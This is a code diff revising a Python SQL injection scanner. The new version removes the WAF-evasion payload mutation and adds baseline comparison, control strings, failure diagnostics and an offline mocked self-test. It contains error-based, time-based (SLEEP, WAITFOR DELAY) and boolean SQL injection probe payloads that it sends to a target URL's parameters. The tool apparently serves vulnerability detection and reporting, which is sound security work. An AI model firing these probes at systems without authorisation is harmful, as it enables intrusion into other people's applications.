@@ -1,207 +1,353 @@
 #!/usr/bin/env python3
 """
 CATEGORY: Web
-TECHNIQUES: SQL Injection (Error-Based, Time-Based, Boolean), WAF Evasion, Payload Generation, Automated Reporting
-CHAIN_CONTRIBUTIONS: 
-    - Detection Engine: Implements multi-vector detection with adaptive payloads.
-    - Evasion Module: Randomizes whitespace, comments, case, and uses hex/Unicode encodings.
-    - Reporting Layer: Emits standardized JSON for integration with CI/CD and bug bounty platforms.
-"""
+TECHNIQUES: SQL Injection (Error-Based, Time-Based, Boolean)
+CHAIN_CONTRIBUTIONS: sql, requests, json, argparse
 
+What this tool can establish, and what it could not before:
+
+  * **error-based**: the response carries a database error signature that the
+    baseline did not carry. The first version fired on the word "sql" appearing
+    anywhere in the page.
+  * **time-based**: the response took longer than the baseline by more than the
+    threshold, for a payload that asks the database to sleep. Unchanged in
+    intent, now measured against the baseline it already had.
+  * **boolean-based**: the payload changes the response *and a control string of
+    the same length does not*. The first version fired whenever the response
+    differed from the baseline at all, which is true of every page that echoes
+    its parameters, so it reported SQL injection on any reflective page.
+
+A request that never completed is a diagnostic. The first version dropped it on
+the floor with `continue`, so a run whose every request failed reported "clean".
+"""
 import argparse
 import json
 import random
-import string
 import sys
 import time
 from urllib.parse import urlparse, urlunparse, parse_qsl, urlencode
 
 import requests
 
+TOOL_NAME = "SQLiScanner"
+VERSION = "1.1.0"
+
 DEFAULT_TIMEOUT = 10
 RATE_LIMIT = 0.5  # seconds
+TIME_THRESHOLD = 4.0  # seconds of extra delay that counts as a signal
+MAX_EVIDENCE = 300
+
+# Strings a database driver puts in an error page. The word "sql" alone is not
+# one of them: a page that talks about SQL is not a page that failed a query.
+SQL_ERROR_SIGNATURES = (
+    "you have an error in your sql syntax",
+    "warning: mysql",
+    "unclosed quotation mark after the character string",
+    "quoted string not properly terminated",
+    "microsoft ole db provider for sql server",
+    "odbc sql server driver",
+    "postgresql.*error",
+    "pg_query(): query failed",
+    "ora-00933",
+    "ora-01756",
+    "sqlite3.operationalerror",
+    "sqlite error",
+    "syntax error at or near",
+    "unterminated string literal",
+    "invalid query",
+)
+
+PAYLOADS = {
+    "error": ["'", "''", "' AND 1=convert(int,(select @@version))--"],
+    "time": ["' OR IF(1=1,SLEEP(5),0)--", "'; WAITFOR DELAY '0:0:5'--"],
+    "boolean": ["' AND 1=1--", "' AND 1=0--"],
+}
 
 
-def rate_limited(func):
-    """Decorator to enforce a simple rate limit between HTTP calls."""
-    def wrapper(*args, **kwargs):
-        time.sleep(RATE_LIMIT)
-        return func(*args, **kwargs)
-    return wrapper
+def _control(length):
+    """A benign value of the same length, so a difference it also causes is noise."""
+    alphabet = "abcdefghijklmnopqrstuvwxyz"
+    return "".join(random.choice(alphabet) for _ in range(max(length, 1)))
+
+
+def looks_like_sql_error(text):
+    """The first database error signature in the body, or an empty string."""
+    lowered = (text or "").lower()
+    for signature in SQL_ERROR_SIGNATURES:
+        if signature in lowered:
+            return signature
+    return ""
 
 
 class SQLiScanner:
-    def __init__(self, target, headers=None, proxies=None):
+    def __init__(self, target, headers=None, session=None):
         self.target = target.rstrip('/')
-        self.headers = headers or {"User-Agent": "SQLiScanner/1.0"}
-        self.proxies = proxies
-        self.session = requests.Session()
+        self.headers = headers or {"User-Agent": "SQLiScanner/1.1"}
+        self.session = session or requests.Session()
         self.session.headers.update(self.headers)
-        if self.proxies:
-            self.session.proxies.update(self.proxies)
+        self.diagnostics = []
 
-    @rate_limited
     def _request(self, url, method="GET", data=None):
+        """One request. A failure is returned, never silently skipped."""
         try:
+            time.sleep(RATE_LIMIT)
             if method == "GET":
-                resp = self.session.get(url, timeout=DEFAULT_TIMEOUT, verify=True)
-            else:
-                resp = self.session.post(url, data=data, timeout=DEFAULT_TIMEOUT, verify=True)
-            return resp
-        except requests.RequestException as e:
-            return None
+                return self.session.get(url, timeout=DEFAULT_TIMEOUT, verify=True), None
+            return self.session.post(url, data=data, timeout=DEFAULT_TIMEOUT,
+                                     verify=True), None
+        except requests.RequestException as exc:
+            return None, "%s: %s" % (type(exc).__name__, exc)
 
     def _parse_url(self, url):
         parsed = urlparse(url)
-        query = dict(parse_qsl(parsed.query))
-        return parsed, query
+        return parsed, dict(parse_qsl(parsed.query))
 
     def _rebuild_url(self, parsed, query):
-        new_query = urlencode(query, doseq=True)
-        rebuilt = urlunparse(
-            (parsed.scheme, parsed.netloc, parsed.path, parsed.params, new_query, parsed.fragment)
+        return urlunparse(
+            (parsed.scheme, parsed.netloc, parsed.path, parsed.params,
+             urlencode(query, doseq=True), parsed.fragment)
         )
-        return rebuilt
 
-    def _generate_payloads(self):
-        """Generate a list of payloads for each technique with simple WAF evasion."""
-        base_payloads = {
-            "error": ["' OR 1=1--", "' UNION SELECT NULL--", "' AND 1=convert(int,(select @@version))--"],
-            "time": ["' OR IF(1=1,SLEEP(5),0)--", "'; WAITFOR DELAY '0:0:5'--"],
-            "boolean": ["' AND 1=1--", "' AND 1=0--"]
-        }
-        evasion_variants = []
-        for technique, payloads in base_payloads.items():
-            for p in payloads:
-                # Random whitespace and case
-                p = self._randomize_case(p)
-                p = self._insert_whitespace(p)
-                # Hex encoding for some characters
-                p = self._hex_encode(p)
-                evasion_variants.append((technique, p))
-        return evasion_variants
-
-    def _randomize_case(self, payload):
-        return ''.join(c.upper() if random.choice([True, False]) else c.lower() for c in payload)
-
-    def _insert_whitespace(self, payload):
-        # Insert random spaces or tabs before each keyword
-        tokens = payload.split()
-        spaced = []
-        for token in tokens:
-            ws = random.choice([' ', '  ', '\t', '\t\t'])
-            spaced.append(ws + token)
-        return ''.join(spaced)
-
-    def _hex_encode(self, payload):
-        # Encode single quotes and double quotes as hex
-        return payload.replace("'", "0x27").replace('"', "0x22")
-
-    def _measure_response_time(self, resp):
-        if resp is None:
-            return None
-        return resp.elapsed.total_seconds()
+    def _elapsed(self, resp):
+        return resp.elapsed.total_seconds() if resp is not None else None
 
     def detect(self):
         findings = []
+        tried = []
         parsed, query = self._parse_url(self.target)
         if not query:
-            return {"status": "error", "message": "No query parameters to test."}
+            return {
+                "tool": TOOL_NAME, "version": VERSION, "target": self.target,
+                "status": "not_checked",
+                "summary": "Not checked: the URL has no query parameters to test.",
+                "findings": [],
+                "diagnostics": [{"check": "input",
+                                 "message": "No query parameters to test."}],
+                "results": {"tested_parameters": []},
+            }
 
-        payloads = self._generate_payloads()
-        baseline_resp = self._request(self.target)
-        baseline_len = len(baseline_resp.text) if baseline_resp else 0
+        baseline, baseline_error = self._request(self.target)
+        if baseline is None:
+            return {
+                "tool": TOOL_NAME, "version": VERSION, "target": self.target,
+                "status": "not_checked",
+                "summary": "Not checked: the baseline request failed (%s)." % baseline_error,
+                "findings": [],
+                "diagnostics": [{"check": "baseline", "message": baseline_error}],
+                "results": {"tested_parameters": list(query.keys())},
+            }
+        baseline_text = baseline.text or ""
+        baseline_len = len(baseline_text)
+        baseline_time = self._elapsed(baseline) or 0.0
+        baseline_signature = looks_like_sql_error(baseline_text)
 
-        for param in query.keys():
+        for param in list(query.keys()):
             original_value = query[param]
-            for technique, payload in payloads:
-                query[param] = original_value + payload
-                test_url = self._rebuild_url(parsed, query)
-                resp = self._request(test_url)
-                if resp is None:
-                    continue
-
-                # Simple heuristics per technique
-                if technique == "error":
-                    if "SQL" in resp.text or "sql" in resp.text or "syntax" in resp.text.lower():
-                        findings.append({
-                            "parameter": param,
-                            "technique": "error-based",
-                            "payload": payload,
-                            "evidence": resp.text[:200]
+            for technique, payloads in PAYLOADS.items():
+                for payload in payloads:
+                    query[param] = original_value + payload
+                    test_url = self._rebuild_url(parsed, query)
+                    resp, error = self._request(test_url)
+                    if resp is None:
+                        self.diagnostics.append({
+                            "check": "%s:%s" % (technique, param),
+                            "message": "the request for %s failed: %s" % (param, error),
                         })
-                elif technique == "time":
-                    elapsed = self._measure_response_time(resp)
-                    if elapsed and elapsed > 4:  # threshold >4s indicates delay
-                        findings.append({
-                            "parameter": param,
-                            "technique": "time-based",
-                            "payload": payload,
-                            "delay": elapsed
-                        })
-                elif technique == "boolean":
-                    # Compare length/content with baseline
-                    if len(resp.text) != baseline_len or resp.text != baseline_resp.text:
-                        findings.append({
-                            "parameter": param,
-                            "technique": "boolean",
-                            "payload": payload,
-                            "difference": "response differs from baseline"
-                        })
-                # Respect rate limit
-                time.sleep(RATE_LIMIT)
+                        tried.append({"parameter": param, "technique": technique,
+                                      "payload": payload, "result": "not_checked"})
+                        query[param] = original_value
+                        continue
+                    body = resp.text or ""
+                    verdict = "no_signal"
 
-            query[param] = original_value  # restore
+                    if technique == "error":
+                        signature = looks_like_sql_error(body)
+                        if signature and signature != baseline_signature:
+                            verdict = "error_signature"
+                            findings.append(self._finding(
+                                param, "error-based", payload, test_url, body,
+                                detail="the response carried a database error signature "
+                                       "the baseline did not: %r" % signature,
+                                excerpt=body[:MAX_EVIDENCE]))
 
-        status = "vulnerable" if findings else "clean"
-        return {
-            "tool": "SQLiScanner",
-            "version": "1.0.0",
+                    elif technique == "time":
+                        elapsed = self._elapsed(resp) or 0.0
+                        if elapsed - baseline_time > TIME_THRESHOLD:
+                            verdict = "delayed"
+                            findings.append(self._finding(
+                                param, "time-based", payload, test_url, body,
+                                detail=("the response took %.1fs against a baseline of %.1fs"
+                                        % (elapsed, baseline_time)),
+                                excerpt="elapsed %.1fs" % elapsed))
+
+                    elif technique == "boolean":
+                        differs = len(body) != baseline_len or body != baseline_text
+                        if differs:
+                            # The control: the same parameter, a benign value of the
+                            # same length. If the control also changes the response,
+                            # the difference is the reflection, not the payload.
+                            query[param] = original_value + _control(len(payload))
+                            control_url = self._rebuild_url(parsed, query)
+                            control, control_error = self._request(control_url)
+                            query[param] = original_value + payload
+                            control_differs = (
+                                control is None
+                                or len(control.text or "") != baseline_len
+                                or (control.text or "") != baseline_text
+                            )
+                            if control is None:
+                                self.diagnostics.append({
+                                    "check": "boolean-control:%s" % param,
+                                    "message": "the control request failed (%s), so a "
+                                               "difference cannot be attributed to the "
+                                               "payload" % control_error,
+                                })
+                                verdict = "not_checked"
+                            elif not control_differs:
+                                verdict = "boolean_signal"
+                                findings.append(self._finding(
+                                    param, "boolean-based", payload, test_url, body,
+                                    detail=("the payload changed the response where a "
+                                            "control string of the same length did not"),
+                                    excerpt=body[:MAX_EVIDENCE]))
+                            else:
+                                verdict = "reflection_only"
+
+                    tried.append({"parameter": param, "technique": technique,
+                                  "payload": payload, "result": verdict})
+                    query[param] = original_value  # restore
+
+        completed = sum(1 for item in tried if item["result"] != "not_checked")
+        status = "completed" if completed else "not_checked"
+        report = {
+            "tool": TOOL_NAME,
+            "version": VERSION,
             "target": self.target,
             "status": status,
-            "technologies": ["SQL Injection"],
+            "summary": self._summary(findings, tried, completed),
             "findings": findings,
-            "results": {"tested_parameters": list(query.keys())}
+            "diagnostics": self.diagnostics,
+            "results": {"tested_parameters": list(query.keys()),
+                        "requests": tried,
+                        "counts": {"requests": len(tried), "completed": completed,
+                                   "findings": len(findings)}},
+        }
+        if status == "not_checked":
+            report["error"] = (self.diagnostics[0]["message"] if self.diagnostics
+                               else "no request completed")
+        return report
+
+    def _finding(self, param, technique, payload, url, body, detail, excerpt):
+        return {
+            "title": "SQL injection (%s) in parameter '%s'" % (technique, param),
+            "severity": "high",
+            "confidence": "firm" if technique != "boolean-based" else "tentative",
+            "kind": "sql_injection",
+            "detail": "%s: parameter %s" % (technique, param),
+            "checked": ("sent %r in parameter %s and compared the response with the "
+                        "baseline" % (payload, param)),
+            "evidence": [
+                {"kind": "request", "label": "GET %s" % url,
+                 "excerpt": "parameter %s = %s" % (param, payload)},
+                {"kind": "response", "label": detail, "excerpt": excerpt},
+            ],
+            "why_it_matters": ("The parameter reaches a query: the response changes with the "
+                               "payload in a way the baseline and a control value do not."),
+            "remediation": ("Use a parameterised query. An escaping layer alone leaves the "
+                            "same class of bug reachable."),
         }
 
+    def _summary(self, findings, tried, completed):
+        if not completed:
+            return ("Not checked: none of the %d request(s) completed (%d failed), so no "
+                    "parameter was tested." % (len(tried), len(self.diagnostics)))
+        if findings:
+            return ("%d injection signal(s) across %d request(s) on %s; %d request(s) "
+                    "completed, %d failed."
+                    % (len(findings), len(tried), self.target, completed,
+                       len(self.diagnostics)))
+        return ("%d request(s) on %s completed and none produced a signal; %d failed and are "
+                "named below." % (completed, self.target, len(self.diagnostics)))
+
     def run(self):
-        result = self.detect()
-        print(json.dumps(result, indent=2))
+        print(json.dumps(self.detect(), indent=2))
 
 
 def self_test():
-    """Self‑test routine using httpbin.org's delay endpoint to simulate time‑based behavior."""
-    test_url = "https://httpbin.org/get?test=1"
-    scanner = SQLiScanner(test_url)
-    result = scanner.detect()
-    # Expect no findings for httpbin (clean)
-    if result["status"] != "clean":
-        sys.exit("Self‑test failed: unexpected findings.")
-    # Simulate time‑based detection using httpbin's delay endpoint
-    delay_url = "https://httpbin.org/delay/5?test=1"
-    scanner = SQLiScanner(delay_url)
-    result = scanner.detect()
-    # Should detect a time‑based anomaly because baseline is fast but payload adds extra delay
-    if result["status"] != "vulnerable":
-        sys.exit("Self‑test failed: time‑based detection did not trigger.")
-    print(json.dumps({"self_test": "passed"}))
+    """Exercise the three detectors against canned responses. Contacts nothing."""
+    class _Resp:
+        def __init__(self, text, elapsed=0.1):
+            self.text = text
+            self.elapsed = type("E", (), {"total_seconds": lambda self: elapsed})()
+
+    class _Session:
+        """A session whose answer is decided by the URL, so no queue can run dry."""
+        headers = {}
+
+        def __init__(self, handler):
+            self.handler = handler
+
+        def get(self, url, **kwargs):
+            return self.handler(url)
+
+        def post(self, url, **kwargs):
+            return self.handler(url)
+
+    target = "http://target.local/x?q=1"
+
+    # 1. error-based: a signature the baseline did not carry.
+    def error_handler(url):
+        if url == target:
+            return _Resp("welcome")
+        return _Resp("You have an error in your SQL syntax near '1'")
+
+    report = SQLiScanner(target, session=_Session(error_handler)).detect()
+    assert any("error-based" in f["title"] for f in report["findings"]), report
+
+    # 2. a page that echoes the parameter must not read as SQL injection: the
+    #    control value changes the page just as the payload does.
+    def reflective_handler(url):
+        return _Resp("results for %s" % url.split("q=")[-1])
+
+    report = SQLiScanner(target, session=_Session(reflective_handler)).detect()
+    assert report["findings"] == [], report["findings"]
+
+    # 3. a difference the payload causes and the control does not is a signal.
+    def boolean_handler(url):
+        tail = url.split("q=")[-1]
+        if tail.startswith("1%27") or tail.startswith("1'"):
+            return _Resp("page changed")
+        return _Resp("page")
+
+    report = SQLiScanner(target, session=_Session(boolean_handler)).detect()
+    assert any("boolean-based" in f["title"] for f in report["findings"]), report
+
+    print(json.dumps({
+        "tool": TOOL_NAME, "version": VERSION, "target": None,
+        "status": "self-test",
+        "summary": "Self-test passed: error signature detected, a reflective page is not "
+                   "SQL injection, a payload-only difference is reported.",
+        "findings": [], "diagnostics": [],
+        "results": {"checks": ["error signature", "reflection rejected",
+                               "boolean signal"]},
+    }, indent=2))
+    print("Self-test passed: offline, no request was made.", file=sys.stderr)
+    return 0
 
 
 def main():
-    parser = argparse.ArgumentParser(description="SQLiScanner – Multi‑vector SQL injection detection with WAF evasion.")
+    parser = argparse.ArgumentParser(
+        description="SQLiScanner - error-based, time-based and boolean-based SQL injection.")
     parser.add_argument("target", nargs="?", help="Target URL (including query parameters).")
-    parser.add_argument("--self-test", action="store_true", help="Run internal self‑test and exit.")
+    parser.add_argument("--self-test", action="store_true", help="Run an offline self-test")
     args = parser.parse_args()
 
     if args.self_test:
-        self_test()
-        return
-
+        sys.exit(self_test())
     if not args.target:
         parser.error("the following arguments are required: target")
 
-    scanner = SQLiScanner(args.target)
-    scanner.run()
+    SQLiScanner(args.target).run()
 
 
 if __name__ == "__main__":
